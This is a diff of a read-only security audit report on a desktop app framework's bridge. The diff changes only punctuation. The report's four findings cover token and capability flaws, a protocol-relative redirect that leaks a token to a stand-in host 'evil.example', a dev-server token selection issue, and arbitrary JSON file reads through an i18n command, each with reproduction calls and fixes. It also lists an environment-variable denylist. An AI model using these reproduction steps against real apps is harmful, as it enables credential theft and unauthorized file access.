@@ -1,17 +1,17 @@
-# Hunt 22 — security: capabilities, tokens, paths, injection
+# Hunt 22, security: capabilities, tokens, paths, injection
 
 Read-only. HEAD `2174a6d`. No source changed. Four findings: two token/capability edges in the
 built bridge, one in the dev Vite path, one arbitrary-file read through `i18n`. Probes ran from
 the approved temp dir; no GUI launch, no cursor movement.
 
-## F1 (HIGH) — `window.create` with a bridge-owned absolute URL mints a `main`-authority document token, so `window:create` alone can cross capability labels
+## F1 (HIGH), `window.create` with a bridge-owned absolute URL mints a `main`-authority document token, so `window:create` alone can cross capability labels
 
-- `src/plugins/window-create.ts:59,62-73` — any absolute URL whose origin equals the recorded bridge
+- `src/plugins/window-create.ts:59,62-73`, any absolute URL whose origin equals the recorded bridge
   (`isBridgeOrigin`) takes the `bridgeOwned` branch. `appDocument()` calls `withoutWindowLabel(url)`,
   which **strips every `?window=`** and adds none, then appends the process seed with `withToken`.
   The native label (`parsed.options.label`) is used only for the adapter's `create` and duplicate
   check (`window-create.ts:80-85`); it never reaches the URL.
-- `src/bridge/server/handler.ts:83-97` — the document route reads `label = windowLabelFromSearch(url.search)`.
+- `src/bridge/server/handler.ts:83-97`, the document route reads `label = windowLabelFromSearch(url.search)`.
   With `window=` stripped, `label` is `undefined`; `mintDocumentToken(ledger, label)` defaults to
   `DEFAULT_WINDOW_LABEL` = `"main"` (`src/bridge/server/document-tokens.ts:43-48`,
   `src/bridge/window-identity.ts:31`). That token's label is the sole authority for the capability
@@ -35,9 +35,9 @@ the approved temp dir; no GUI launch, no cursor movement.
   same way `withForcedWindowLabel` does for relative URLs. Do not rely on a page-readable query for
   authority; carry the native label out of band and refuse to mint when they disagree.
 
-## F2 (HIGH, still open) — protocol-relative redirect sends the freshly minted token to a foreign origin, and that token carries `main` authority
+## F2 (HIGH, still open), protocol-relative redirect sends the freshly minted token to a foreign origin, and that token carries `main` authority
 
-- `src/bridge/server/handler.ts:90-97` — the 302 builds `location` as
+- `src/bridge/server/handler.ts:90-97`, the 302 builds `location` as
   `` `${location.pathname}${location.search}${location.hash}` ``. A path beginning `//` is a
   protocol-relative URL; the minted document token is placed in that relative `Location`.
 - Reached by the same `window.create` call as F1 with `url = location.origin + "//evil.example/x"`.
@@ -56,9 +56,9 @@ the approved temp dir; no GUI launch, no cursor movement.
   with `//` (or `\`), or emit an absolute `http://127.0.0.1:<port>/...` Location built from a
   normalised path, before any token is minted.
 
-## F3 (MEDIUM, dev only) — `crust/vite` hands any `?window=<label>` to the page's token selection, so a low-grant dev page can choose a high-grant credential
+## F3 (MEDIUM, dev only), `crust/vite` hands any `?window=<label>` to the page's token selection, so a low-grant dev page can choose a high-grant credential
 
-- `src/vite.ts:73-84,99-100` — `labelOf(ctx)` reads `window` straight from the dev request URL;
+- `src/vite.ts:73-84,99-100`, `labelOf(ctx)` reads `window` straight from the dev request URL;
   `pageToken = tokens?.[label] ?? token`. The handshake carries one token per configured window
   label (`src/runtime-host.ts:81-91`), so the query parameter decides which bearer credential is
   injected into the served HTML.
@@ -85,12 +85,11 @@ the approved temp dir; no GUI launch, no cursor movement.
 Read the whole dev path before choosing; neither fix can be built on a server-side fact here, and the
 only credential-free constraint would widen grants or delete a working dev feature.
 
-- `src/app-windows.ts:35` navigates a dev window straight to `withWindowLabel(devUrl, window.label)` —
-  a `?window=` on the Vite origin with no `?token=`, no header and no per-window cookie. Everything
+- `src/app-windows.ts:35` navigates a dev window straight to `withWindowLabel(devUrl, window.label)`, a `?window=` on the Vite origin with no `?token=`, no header and no per-window cookie. Everything
   after load is page-controlled: `history.replaceState` rewrites `location.search`, and a same-origin
   iframe of `?window=admin` hands its `window.__CRUST__.token` to the low-grant page.
-- `src/runtime.ts:152-154` records no bridge token under `dev.url` — publishing one into a Vite-served
-  URL would only put it in the dev server log — so the dev navigation carries no credential to bind.
+- `src/runtime.ts:152-154` records no bridge token under `dev.url`, publishing one into a Vite-served
+  URL would only put it in the dev server log, so the dev navigation carries no credential to bind.
 - Vite's `IndexHtmlTransformContext` exposes only `path`, `filename`, `server`, `bundle`, `chunk` and
   `originalUrl` (`node_modules/vite/dist/node/index.d.ts:1923-1936`): no request, no headers, no
   client identity. A `configureServer` middleware could read `Referer`, but a page can suppress or
@@ -112,15 +111,15 @@ document's token is bound to its window when served, and dev is not a security b
 not protect: a page on the `crust dev` origin can select any configured label's token via `?window=`.
 An app that needs the distinction to hold must test the built app.
 
-## F4 (MEDIUM) — `i18n.load` reads arbitrary directories and returns their JSON, bypassing `fs.scope` and the `fs` capability
+## F4 (MEDIUM), `i18n.load` reads arbitrary directories and returns their JSON, bypassing `fs.scope` and the `fs` capability
 
-- `src/plugins/i18n.ts:119-125` — `load` is a page-callable command taking `args.directory` with no
+- `src/plugins/i18n.ts:119-125`, `load` is a page-callable command taking `args.directory` with no
   validation and no scope check; it merges the loader's result into the live catalogue.
-- `src/plugins/i18n-load.ts:17-47` — `readdir(directory)` then `readFile(join(directory, file))` for
+- `src/plugins/i18n-load.ts:17-47`, `readdir(directory)` then `readFile(join(directory, file))` for
   every `*.json`; any absolute path or `..` walk is accepted. `i18n.messages`
   (`i18n.ts:86-95`) returns the whole table for a named locale, and `translate` returns one value.
-- Reached: a page granted `i18n:load` and `i18n:messages` — with **no** `fs` capability and no
-  `fs.scope` prefix — calls `crust.invoke("i18n", "load", { directory: "/some/other/app/data" })`
+- Reached: a page granted `i18n:load` and `i18n:messages`, with **no** `fs` capability and no
+  `fs.scope` prefix, calls `crust.invoke("i18n", "load", { directory: "/some/other/app/data" })`
   then `crust.invoke("i18n", "messages", { locale: "store" })`, reading JSON files outside the
   app's data root. The path is not canonicalised, so a symlink inside an allowed directory is also
   followed. This is a separate read primitive from `fs`, which has `scope.check` on every path
@@ -152,7 +151,7 @@ An app that needs the distinction to hold must test the built app.
   `Bun.spawn` with no shell string; program realpath-checked against the allow list; page `env`
   refused without host opt-in, injection names folded on Windows. The denylist still omits
   `NODE_PATH`, `PYTHONPATH`, `PERL5LIB`, `RUBYLIB`, `GIT_SSH_COMMAND`, `PHPRC`, `PATH`
-  (hunt-20/04-shell-sidecar.md, unchanged) — no new instance claimed here.
+  (hunt-20/04-shell-sidecar.md, unchanged), no new instance claimed here.
 - `updater` (`updater-download.ts:36-69`, `updater-url.ts:22-43`, `updater-slip.ts:25-114`):
   mandatory sha256, https only unless opt-in, pinned pubkey when configured, zip names/symlinks
   checked before extraction. Token ledger, CSP nonce and referrer policy unchanged from prior
